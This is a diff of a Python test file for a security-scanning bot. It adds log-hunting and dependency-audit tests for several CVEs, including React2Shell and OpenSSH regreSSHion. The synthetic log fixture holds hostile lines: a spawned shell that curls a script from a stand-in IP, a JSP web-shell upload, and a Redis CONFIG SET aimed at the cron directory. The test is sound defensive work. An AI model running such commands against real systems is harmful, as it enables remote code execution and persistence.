@@ -19,7 +19,11 @@ from enixera_sec_bot.core.db_adapter import (
     get_db_adapter,
 )
 from enixera_sec_bot.core.env_vault import EnvVault
-from enixera_sec_bot.core.host_audit import evaluate_nemesiis_posture
+from enixera_sec_bot.core.host_audit import (
+    audit_config_directory,
+    evaluate_nemesiis_posture,
+    evaluate_openssh_version_cve,
+)
 from enixera_sec_bot.core.log_hunter import scan_log_paths
 from enixera_sec_bot.core.log_watcher import RealTimeLogWatcher
 from enixera_sec_bot.core.snapshot_analyzer import analyze_snapshot
@@ -310,5 +314,53 @@ def test_nemesiis_log_and_snapshot_detection(tmp_path: Path) -> None:
     res = analyze_snapshot(snap, server_profile="windows-server")
     snap_ids = {f["id"] for f in res["all_findings"]}
     assert "SG-IIS-NEMESIIS-EXPOSED" in snap_ids
+    assert "SG-IIS-BLEED-EXPOSED" in snap_ids
     assert "SG-IIS-NEMESIIS-URI-PROBE" in snap_ids
+
+
+def test_multi_cve_detection_suite(tmp_path: Path) -> None:
+    # 1. Log hunting for React2Shell, IIS2Bleed, Tomcat, Redis, and OpenSSH regreSSHion
+    multi_log = tmp_path / "server_events.log"
+    multi_log.write_text(
+        'GET /WEB~1.CONFIG 404.7 206\n'
+        'node.exe next-server Next-Action spawned /bin/sh -c "curl http://198.51.100.9/a.sh"\n'
+        '"PUT /uploads/shell.jsp HTTP/1.1" 201\n'
+        'CONFIG SET dir /var/spool/cron/\n'
+        'sshd[4242]: fatal: Timeout before authentication for 203.0.113.10\n',
+        encoding="utf-8",
+    )
+    hunt = scan_log_paths([str(multi_log)], enrich_catalog=False)
+    ids = {f["id"] for f in hunt["findings"]}
+    assert {
+        "SG-IIS-BLEED-PROBE",
+        "SG-WEB-REACT2SHELL",
+        "SG-TOMCAT-RCE",
+        "SG-REDIS-RCE",
+        "SG-OPENSSH-REGRESSHION",
+    }.issubset(ids)
+
+    # 2. React2Shell (CVE-2025-55182) package.json audit (vulnerable vs patched)
+    vuln_dir = tmp_path / "vuln_web"
+    vuln_dir.mkdir()
+    (vuln_dir / "package.json").write_text(
+        json.dumps({"dependencies": {"next": "15.1.2", "react-server-dom-webpack": "19.1.0"}}),
+        encoding="utf-8",
+    )
+    cfg_findings = audit_config_directory(vuln_dir)
+    cfg_ids = {f["id"] for f in cfg_findings}
+    assert {"SG-CVE-2025-55182-REACT", "SG-CVE-2025-55182-NEXTJS"}.issubset(cfg_ids)
+
+    safe_dir = tmp_path / "safe_web"
+    safe_dir.mkdir()
+    (safe_dir / "package.json").write_text(
+        json.dumps({"dependencies": {"next": "15.1.9", "react-server-dom-webpack": "19.1.2"}}),
+        encoding="utf-8",
+    )
+    assert audit_config_directory(safe_dir) == []
+
+    # 3. OpenSSH CVE-2024-6387 (regreSSHion) version check
+    assert evaluate_openssh_version_cve("OpenSSH_9.6p1 Ubuntu-3ubuntu13", "", "ssh-01")
+    assert evaluate_openssh_version_cve("OpenSSH_9.6p1", "LoginGraceTime 0\n", "ssh-01") == []
+    assert evaluate_openssh_version_cve("OpenSSH_9.8p1 Debian-1", "", "ssh-02") == []
+
 
